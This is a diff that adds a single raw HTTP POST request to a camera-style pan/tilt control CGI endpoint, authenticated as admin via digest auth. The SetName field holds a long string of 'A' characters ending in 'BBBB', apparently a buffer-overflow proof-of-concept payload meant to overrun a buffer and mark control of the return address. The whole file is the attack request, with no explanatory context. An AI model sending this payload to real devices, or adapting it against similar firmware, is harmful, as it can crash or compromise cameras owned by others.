@@ -1,0 +1,8 @@
+POST /frame/pantiltcontrol.cgi HTTP/1.1
+Host: <host>
+Referer: http://<host>/pantilt.htm
+Authorization: Digest username="admin", realm="_00", nonce="<server-nonce>", uri="/frame/pantiltcontrol.cgi", response="<digest>", qop=auth, nc=00000001, cnonce="0a4f113b"
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 164
+
+SetName=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABBBB&PanTiltHorizontal=1&PanTiltVertical=1&SetPosition=1
